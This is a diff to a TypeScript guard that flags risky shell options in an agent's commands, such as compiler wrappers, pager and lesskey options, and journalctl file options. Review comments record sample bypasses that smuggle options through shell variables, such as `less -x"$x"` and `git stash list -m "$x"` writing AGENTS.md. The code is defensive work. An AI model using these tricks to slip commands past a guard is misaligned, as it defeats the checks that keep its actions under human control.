+const PM: Keyed = { values: ["-w", "--workspace", "--filter", "-F", "-p", "--package", "--bin", "--test", "--example", "--bench", "--features", "--target", "-j", "--jobs", "--profile", "-run", "-bench", "-count", "-timeout", "-tags", "-skip", "-parallel", "-cpu", "-benchtime"], checked: ["--prefix", "--cwd", "--manifest-path", "--config", "--target-dir", ...PM_PROGRAM_OPTIONS, "-toolexec", "-exec", "-vettool", "-ldflags", "--ldflags", "-gcflags", "--gcflags", "-asmflags", "--asmflags", "-gccgoflags", "--gccgoflags", "-o", "-C", "-modfile", "-overlay", "-pkgdir", "--toolexec", "--exec", "--vettool"], letters: "CZ", attached: false, subs: 2 };
 const KEYED: Record<string, Keyed> = {
   find: { values: FIND_VALUES, checked: ["-fprint", "-fprintf", "-fls"], dashDash: false },
   make: { optional: ["-j", "-l", "--jobs", "--load-average"], values: ["-o", "-W", "--old-file", "--what-if", "--assume-old", "--assume-new", "--new-file"], checked: ["--file", "--makefile", "--include-dir", "--directory", "--eval"], letters: "fCIE", dashDash: false, named: true },
@@ -9114,7 +9946,7 @@ const KEYED: Record<string, Keyed> = {
   go: { ...PM, values: ["-C", "-p", "-run", "-bench", "-count", "-timeout", "-tags", "-skip", "-parallel", "-cpu", "-benchtime"] },
   // Council project review 2, round 2 (Mythos): the compilers and build tools whose options
   // buildToolProblem reads by name.
-  gcc: { checked: ["-wrapper", "--prefix", "-specs", "--specs", "-Xclang", "-Xlinker", "--for-linker", "--ld-path", "--gcc-toolchain", "--gcc-install-dir", "-fuse-ld"], letters: "B", dashDash: false },
+  gcc: { checked: ["-wrapper", "--prefix", "-specs", "--specs", "-Xclang", "-Xlinker", "--for-linker", "--ld-path", "--gcc-toolchain", "-gcc-toolchain", "--gcc-install-dir", "-gcc-install-dir", "-fuse-ld"], letters: "B", dashDash: false },
   rustc: { checked: ["-C", "--codegen", "-Z"], letters: "CZ" },
   ccache: { checked: ["--set-config"], letters: "o", dashDash: false },
   cmake: { checked: ["-E", "-P", "-C", "-D", "--toolchain"], letters: "EPCD" },
@@ -9128,14 +9960,16 @@ const KEYED: Record<string, Keyed> = {
   venv: { checked: ["--upgrade-deps", "--clear", "--prompt"] },
   cloc: { values: ["--exclude-dir", "--exclude-ext", "--exclude-lang", "--include-lang", "--include-ext", "--match-f", "--not-match-f", "--match-d", "--not-match-d", "--timeout", "--processes"], checked: ["--out", "--report-file", "--vcs", "--list-file", "--exclude-list-file", "--read-lang-def", "--force-lang-def", "--write-lang-def", "--write-lang-def-incl-dup", "--script-lang", "--sql", "--sql-append", "--strip-comments", "--strip-str-comments", "--config", "--diff", "--git-diff-rel", "--git-diff-all"] },
   tree: { values: ["-L", "-P", "-I", "-T", "-H", "--filelimit", "--timefmt", "--charset", "--sort"], checked: ["-o"], letters: "o", attached: false },
-  rustfmt: { values: ["--edition", "--color", "--emit", "--files-with-diff"], checked: ["--config-path", "--config"] },
+  rustfmt: { values: ["--edition", "--color", "--emit"], checked: ["--config-path", "--config"] },
   gzip: { checked: ["-S", "--suffix", "-o", "--output", "--output-dir-flat", "--output-dir-mirror", "--files", "--files0", "--filelist", "--patch-from"], letters: "So" },
   gh: { values: ["-R", "--repo", "-q", "--jq", "-t", "--template"], checked: ["-X", "--method", "-f", "-F", "--field", "--raw-field", "--input", "-H", "--header"], letters: "XfFH" },
   sysctl: { named: true, dashDash: false },
   // (Project review 5, round 4, Mythos: `journalctl --cursor-file`, `nm --plugin`, read by name.)
   // (Round 5, Opus and Mythos: `-n` / `--lines` take the next word only when it is a number, as
   // make's `-j`: `x=--cursor-file=../x; journalctl -n "$x"`.)
-  journalctl: { optional: ["-n", "--lines"], values: ["-u", "--unit", "--user-unit", "-p", "--priority", "-t", "--identifier", "-S", "--since", "-U", "--until", "-o", "--output", "-g", "--grep"] },
+  // (Project review 7, round 19, Sol: and the options that name the files or the tree it reads,
+  // `--file="$f"`.)
+  journalctl: { optional: ["-n", "--lines"], values: ["-u", "--unit", "--user-unit", "-p", "--priority", "-t", "--identifier", "-S", "--since", "-U", "--until", "-o", "--output", "-g", "--grep"], checked: ["--file", "-D", "--directory", "--root", "--image", "-M", "--machine"], letters: "DM" },
   nm: {},
   // (Round 5, Mythos: `setfacl "--res${u}tore=acl.txt"`, `x=--restore=acl.txt; setfacl $x`: the
   // rules read `--restore` by name. And loginctl, whose subcommand they read by position as
@@ -9145,8 +9979,25 @@ const KEYED: Record<string, Keyed> = {
   llamastash: {},
   docker: {},
   systemctl: {},
+  // (Project review 7: programs of the read-only list whose options the rules now read by name,
+  // `ss -K`, `pacman -Fy`, `hostname -F`.)
+  ss: { values: ["-f", "--family", "-A", "--query", "--socket"] },
+  pacman: {},
+  hostname: {},
+  // (Round 27, Opus: less/more, bat, fastfetch and dmesg have options the rules read by name, so a
+  // word an expansion turns into an option goes to the decider, `x=lesskey-src; less --$x k`.)
+  // (Round 28, Opus, Sol: `-p` is a pattern less types as keys, and `-T` names a tags file: both
+  // checked, `less -p"$x"`.)
+  // (Round 29, Opus, Sol: less reads on after an attached value, a number up to its first
+  // non-digit, a string up to `$`, so a run-time value can hold more options, `x='4
+  // --lesskey-src=k'; less -x"$x"`: every option that takes a value is checked.)
+  less: { checked: ["-o", "-O", "--log-file", "--LOG-FILE", "-k", "--lesskey-file", "--lesskey-src", "-p", "--pattern", "-T", "--tag-file", "-x", "--tabs", "-j", "--jump-target", "-z", "--window", "-b", "--buffers", "-h", "--max-back-scroll", "-y", "--max-forw-scroll", "-P", "--prompt", "-t", "--tag", "-#", "--shift"], letters: "oOkpTxjzbhyPt#" },
+  bat: { values: ["-l", "--language", "-H", "--highlight-line", "-m", "--map-syntax", "-r", "--line-range", "--theme", "--style", "--tabs", "--wrap", "--terminal-width", "--color", "--decorations", "--italic-text", "--paging"], checked: ["--pager"] },
+  fastfetch: {},
+  dmesg: {},
 };
-for (const [alias, name] of [["cc", "gcc"], ["g++", "gcc"], ["c++", "gcc"], ["clang", "gcc"], ["clang++", "gcc"], ["gmake", "make"], ["gtar", "tar"], ["bsdtar", "tar"], ["fdfind", "fd"], ["gawk", "awk"], ["mawk", "awk"], ["nawk", "awk"], ["pnpm", "npm"], ["yarn", "npm"], ["bun", "npm"], ["pip", "npm"], ["pip3", "npm"], ["gem", "npm"], ["uv", "npm"], ["poetry", "npm"], ["pipenv", "npm"], ["pdm", "npm"], ["hatch", "npm"], ["bundle", "npm"], ["gunzip", "gzip"], ["zcat", "gzip"], ["xz", "gzip"], ["unxz", "gzip"], ["xzcat", "gzip"], ["lzma", "gzip"], ["unlzma", "gzip"], ["lzcat", "gzip"], ["zstd", "gzip"], ["unzstd", "gzip"], ["zstdcat", "gzip"], ["zstdmt", "gzip"], ["bzip2", "gzip"], ["bunzip2", "gzip"], ["bzcat", "gzip"]]) KEYED[alias] = KEYED[name];
+KEYED.more = KEYED.less;
+for (const [alias, name] of [["cc", "gcc"], ["g++", "gcc"], ["c++", "gcc"], ["clang", "gcc"], ["clang++", "gcc"], ["gmake", "make"], ["gtar", "tar"], ["bsdtar", "tar"], ["fdfind", "fd"], ["gawk", "awk"], ["mawk", "awk"], ["nawk", "awk"], ["pnpm", "npm"], ["yarn", "npm"], ["bun", "npm"], ["pip", "npm"], ["pip3", "npm"], ["gem", "npm"], ["uv", "npm"], ["poetry", "npm"], ["pipenv", "npm"], ["pdm", "npm"], ["hatch", "npm"], ["bundle", "npm"], ["gunzip", "gzip"], ["zcat", "gzip"], ["xz", "gzip"], ["unxz", "gzip"], ["xzcat", "gzip"], ["lzma", "gzip"], ["unlzma", "gzip"], ["lzcat", "gzip"], ["zstd", "gzip"], ["unzstd", "gzip"], ["zstdcat", "gzip"], ["zstdmt", "gzip"], ["bzip2", "gzip"], ["bunzip2", "gzip"], ["bzcat", "gzip"], ["paru", "pacman"], ["yay", "pacman"]]) KEYED[alias] = KEYED[name];
 const GIT_VALUES: Record<string, string[]> = {
   commit: ["-m", "-F", "-C", "-c", "-t", "--message", "--file", "--author", "--date", "--template", "--reuse-message", "--reedit-message", "--fixup", "--squash", "--trailer", "--cleanup"],
   tag: ["-m", "-F", "--message", "--file"],
@@ -9167,7 +10018,7 @@ const GIT_CHECKED = ["--output", "--output-directory", "--upload-pack", "--recei
 // read options after a `--` that was an option's value, so `named` spares nothing there. (Round 8
 // cross-checks, Opus: git grep, format-patch, log/show's `--decorate-refs` and `-qL`, shortlog's
 // revision options all do; git is read bluntly, every subcommand rereads.)
-function riskyWord(spec: Keyed, args: string[], safe?: (word: string) => boolean, byName?: () => void, flags?: string, rereads = false): string | undefined {
+function riskyWord(spec: Keyed, args: string[], safe?: (word: string) => boolean, byName?: () => void, flags?: string, rereads = false, longFlags: string[] = []): string | undefined {
   let ended = false;
   let soft = false;
   let operand = false;
@@ -9194,7 +10045,7 @@ function riskyWord(spec: Keyed, args: string[], safe?: (word: string) => boolean
       ended = true;
       const before = unmark(args[i - 1] ?? "");
       // (Round 8 tests: `wc -l -- "$f"`, `du -sh -- "$dir"` end their options at the `--`.)
-      const flagsOnly = /^-\d+$/.test(before) || (flags !== undefined && /^-[^-]/.test(before) && !MARKS.test(args[i - 1] ?? "") && [...before.slice(1)].every((l) => flags.includes(l)));
+      const flagsOnly = /^-\d+$/.test(before) || (!MARKS.test(args[i - 1] ?? "") && longFlags.includes(before)) || (flags !== undefined && /^-[^-]/.test(before) && !MARKS.test(args[i - 1] ?? "") && [...before.slice(1)].every((l) => flags.includes(l)));
       soft = before !== "--" && before.startsWith("-") && !(before.startsWith("--") && before.includes("=")) && !flagsOnly;
       continue;
     }
@@ -9241,7 +10092,9 @@ function riskyWord(spec: Keyed, args: string[], safe?: (word: string) => boolean
         const name = unmark(w.slice(0, eq < 0 ? at : eq));
         // (Project review 5, round 2, Mythos: a letter whose value a check reads takes the rest
         // of its word, an `=` in it too: `cmake -DCMAKE_C_FLAGS="$CFLAGS"`.)
-        const letter = !w.startsWith("--") && !!spec.letters?.includes(name[1]);
+        // (Project review 7, from review 5: cmake's build type and a few switches name no
+        // program or file, `cmake -DCMAKE_BUILD_TYPE="$t"`.)
+        const letter = !w.startsWith("--") && !!spec.letters?.includes(name[1]) && !(spec === KEYED.cmake && CMAKE_PLAIN_D.test(name));
         if (eq < 0 || eq > at || letter || spec.checked?.some((c) => c === name || (c.startsWith("--") && name.length >= 3 && c.startsWith(name)))) return plain;
         continue;
       }
@@ -9402,7 +10255,7 @@ export function expansionProblem(command: string, cwd?: string): GuardVerdict | 
         // `git stash list -m "$x"` with x=--output=AGENTS.md.)
         const next = unmark(args[i + 1] ?? "");
         const stashOwn = unmark(sub) !== "stash" || next === "" || next.startsWith("-") || next === "push" || next === "store";
-        found ??= riskyWord({ values: stashOwn ? (GIT_VALUES[unmark(sub)] ?? []) : [], checked: GIT_CHECKED, letters: ["format-patch", "archive"].includes(unmark(sub)) ? "o" : "", named: true }, args.slice(i + 1), undefined, byName, GIT_DASH_DASH[unmark(sub)], true);
+        found ??= riskyWord({ values: stashOwn ? (GIT_VALUES[unmark(sub)] ?? []) : [], checked: GIT_CHECKED, letters: ["format-patch", "archive"].includes(unmark(sub)) ? "o" : "", named: true }, args.slice(i + 1), undefined, byName, GIT_DASH_DASH[unmark(sub)], true, GIT_DASH_DASH_LONG[unmark(sub)]);
         // (Project review 5, round 2, Mythos: the two paths of `git diff --no-index` are files
         // outside git's store, behind `--` too, and git takes that reading by itself where two
         // paths follow the options and one lies outside the repository: `git diff --no-index --
@@ -9426,7 +10279,7 @@ export function expansionProblem(command: string, cwd?: string): GuardVerdict | 
         const mod = m0 === "-m" ? unmark(args[1] ?? "") : m0.startsWith("-m") && m0.length > 2 ? m0.slice(2) : undefined;
         const rest = m0 === "-m" ? args.slice(2) : args.slice(1);
         if (mod && Object.hasOwn(KEYED, mod)) found = riskyWord(KEYED[mod], rest);
-      } else if (Object.hasOwn(KEYED, name)) found = riskyWord(KEYED[name], args, undefined, byName, DASH_DASH[name]);
+      } else if (Object.hasOwn(KEYED, name)) found = riskyWord(KEYED[name], args, undefined, byName, DASH_DASH[name], false, DASH_DASH_LONG[name]);
       // (Project review 5, round 1, Mythos: managerProblem reads the script of `npm run` and the
       // package of `npm pack` / `npm view` by name, wherever they stand after that word, behind
       // `--` too: `npm run "en${x:-v}"`, `npm run -- "$x"`, `npm view "x${spec}"`. A visible
@@ -9478,6 +10331,18 @@ export function expansionProblem(command: string, cwd?: string): GuardVerdict | 
       // and managerProblem read it there: `npm audit -- "fix$u"`, `uv pip -- "install$u" x`, `go
       // tool -- "test2json$u" cmd`, `go run -- "pkg$v"`.)
       const through = name === "go" ? ["tool", "run"] : name === "uv" ? ["pip"] : NPM_FAMILY.includes(name) ? ["audit"] : [];
+      // (Project review 7, round 79, Opus: past `go tool`, the tool reads its own flags, which go's
+      // table does not describe, `go tool pprof -tags "$P"` (pprof's -tags takes no value): any
+      // word bash builds at run time there is the decider's.)
+      // (Round 80, Opus, Sol: wherever `tool` stands after go's global options, `go -C . tool`.)
+      const goSub = name === "go" ? args.findIndex((w, i) => !unmark(w).startsWith("-") && !(i > 0 && /^-C$/.test(unmark(args[i - 1])))) : -1;
+      if (found === undefined && name === "go" && goSub >= 0 && unmark(args[goSub]) === "tool") {
+        const built = args.slice(goSub + 1).find((w) => MARKS.test(w));
+        if (built !== undefined) {
+          found = unmark(built);
+          named = true;
+        }
+      }
       if (found === undefined && handed >= 0 && args.slice(0, handed).some((w) => through.includes(unmark(w)))) {
         const behind = args.slice(handed + 1).find((w) => MARKS.test(w));
         if (behind !== undefined) {
@@ -9577,4 +10442,5 @@ export function expansionProblem(command: string, cwd?: string): GuardVerdict | 
 }
 
 // (Round 43: see rules.ts `bare`.)
-bare(MAKE_OPTIONS, PATCH_OPTIONS, TAR_OPTIONS, QUOTED, GIT_KEYED_OPTIONS, GIT_MESSAGE_FLAGS, GIT_MESSAGE_SHORT, GIT_OPTIONS, GIT_VALUE_OPTIONS, INSTALLERS, GLOB_CLASSES, GLOB_CLASS_TESTS, DASH_DASH, GIT_DASH_DASH, RUNNERS, WRAPPER_SPECS, WRAPPER_OPERANDS, RUNNER_SPECS, PM_GLOBALS, COPY_OPTIONS, GIT_LIST_OPTIONS, LIST_OPTIONS, RUNNER_SELECTORS, KEYED, GIT_VALUES);
+// (Project review 7, round 56, Neon: the long-flag tables too, `git toString -- "$x"` threw.)
+bare(DASH_DASH_LONG, GIT_DASH_DASH_LONG, MAKE_OPTIONS, PATCH_OPTIONS, TAR_OPTIONS, QUOTED, GIT_KEYED_OPTIONS, GIT_MESSAGE_FLAGS, GIT_MESSAGE_SHORT, GIT_OPTIONS, GIT_VALUE_OPTIONS, INSTALLERS, GLOB_CLASSES, GLOB_CLASS_TESTS, DASH_DASH, GIT_DASH_DASH, RUNNERS, WRAPPER_SPECS, WRAPPER_OPERANDS, RUNNER_SPECS, PM_GLOBALS, COPY_OPTIONS, GIT_LIST_OPTIONS, LIST_OPTIONS, RUNNER_SELECTORS, KEYED, GIT_VALUES);
